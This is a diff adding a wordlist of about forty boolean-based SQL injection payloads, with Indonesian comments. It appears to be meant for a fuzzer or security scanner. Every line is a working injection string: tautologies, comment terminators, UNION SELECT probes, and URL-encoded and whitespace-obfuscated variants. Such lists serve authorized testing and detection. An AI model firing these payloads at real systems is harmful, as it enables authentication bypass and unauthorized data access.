@@ -1,0 +1,41 @@
+# Boolean-based SQL Injection Payloads
+# Satu payload per baris
+# Baris yang dimulai dengan # adalah komentar
+
+' OR '1'='1
+' OR '1'='1' --
+' OR '1'='1' #
+" OR "1"="1
+' OR 1=1 --
+' OR 1=1 #
+1' OR '1'='1
+1 OR 1=1
+') OR ('1'='1
+')) OR (('1'='1
+' OR 'a'='a
+" OR "a"="a
+') OR ('a'='a
+1'='1
+'='1
+' OR ''='
+admin'--
+' OR 1=1 LIMIT 1 --
+' OR 1=1 LIMIT 1#
+1' OR '1'='1'/*
+' OR 1=1-- -
+' OR 1=1#
+" OR 1=1-- -
+" OR 1=1#
+' UNION SELECT NULL--
+' UNION SELECT NULL,NULL--
+' OR 1=1/*
+1' OR 1=1/*
+%27%20OR%201%3D1--
+%27%20OR%20%271%27%3D%271
+'/**/OR/**/1=1--
+'%09OR%091=1--
+'%0AOR%0A1=1--
+' oR '1'='1
+' Or '1'='1
+('1'='1')
+((1=1))
